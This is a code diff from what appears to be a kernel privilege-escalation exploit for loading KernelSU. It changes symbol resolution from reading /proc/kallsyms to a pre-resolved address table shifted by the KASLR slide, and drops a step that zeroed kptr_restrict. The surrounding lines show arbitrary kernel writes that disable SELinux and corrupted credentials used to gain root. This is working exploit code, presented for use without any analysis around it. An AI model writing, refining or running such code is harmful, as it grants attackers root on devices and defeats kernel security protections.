@@ -57,6 +57,7 @@
 #include <linux/module.h>
 
 #include "kbuilds.h"
+#include "ksu_syms_ab16012876.h"
 
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
@@ -1814,40 +1815,20 @@ static int parse_ko_undefs(void *ko, size_t ko_len,
     return count;
 }
 
-static int resolve_from_kallsyms(struct undef_sym *undefs, int n_undef)
+static int resolve_from_preresolved(struct undef_sym *undefs, int n_undef)
 {
-    int fd = open("/proc/kallsyms", O_RDONLY);
-    if (fd < 0) return -1;
-    char buf[4096];
-    int remaining = 0, resolved = 0;
-    while (resolved < n_undef) {
-        ssize_t r = read(fd, buf + remaining, sizeof(buf) - 1 - remaining);
-        if (r <= 0) break;
-        remaining += (int)r;
-        buf[remaining] = '\0';
-        char *line = buf;
-        while (1) {
-            char *nl = strchr(line, '\n');
-            if (!nl) break;
-            *nl = '\0';
-            unsigned long long addr = 0;
-            char type = 0;
-            char name[256] = {0};
-            if (sscanf(line, "%llx %c %255s", &addr, &type, name) >= 3 && addr) {
-                for (int i = 0; i < n_undef; i++) {
-                    if (!undefs[i].addr && !strcmp(undefs[i].name, name)) {
-                        undefs[i].addr = addr;
-                        resolved++;
-                        break;
-                    }
-                }
+    int resolved = 0;
+    for (int i = 0; i < n_undef; i++) {
+        if (undefs[i].addr)
+            continue;
+        for (int j = 0; j < KSU_PRERESOLVED_COUNT; j++) {
+            if (!strcmp(undefs[i].name, ksu_preresolved[j].name)) {
+                undefs[i].addr = ksu_preresolved[j].static_addr + g_slide;
+                resolved++;
+                break;
             }
-            line = nl + 1;
         }
-        remaining = (int)(buf + remaining - line);
-        if (remaining > 0) memmove(buf, line, (size_t)remaining);
     }
-    close(fd);
     return resolved;
 }
 
@@ -1892,9 +1873,9 @@ static int load_kernelsu(void)
     }
     logf("[load] %d undefined symbols to resolve\n", n_undef);
 
-    logf("[load] resolving from kallsyms...\n");
-    int resolved = resolve_from_kallsyms(undefs, n_undef);
-    logf("[load] resolved %d / %d symbols\n", resolved, n_undef);
+    logf("[load] resolving from pre-resolved symbol table...\n");
+    int resolved = resolve_from_preresolved(undefs, n_undef);
+    logf("[load] resolved %d / %d symbols from preresolved table\n", resolved, n_undef);
 
     int unresolved = 0;
     for (int i = 0; i < n_undef; i++) {
@@ -2536,15 +2517,8 @@ int main(int argc, char **argv)
             if (stage_write(se_lm - 7, 0, "selinux", raw, NULL))
                 park_forever("selinux write failed");
         }
-        if (KPTR_RESTRICT_STATIC)
-        {
-            unsigned long long kp_lm = kimg_to_lm(KPTR_RESTRICT_STATIC);
-            logf("[+] zeroing kptr_restrict via LM %#llx...\n", kp_lm);
-            if (stage_write(kp_lm, 0, "kptr_restrict", raw, NULL))
-                logf("[!] kptr_restrict write failed (non-fatal)\n");
-            else
-                logf("[+] kptr_restrict zeroed\n");
-        }
+        /* kptr_restrict write skipped — pre-resolved symbols eliminate
+         * the need for /proc/kallsyms, saving one exploit write */
         /* uid/gid in the cred are corrupted by rb_erase, but the child
          * has FULLCAP (caps at off 0x28+ are untouched) and can call
          * setresuid(0,0,0)/setresgid(0,0,0) itself — saves 6 exploit
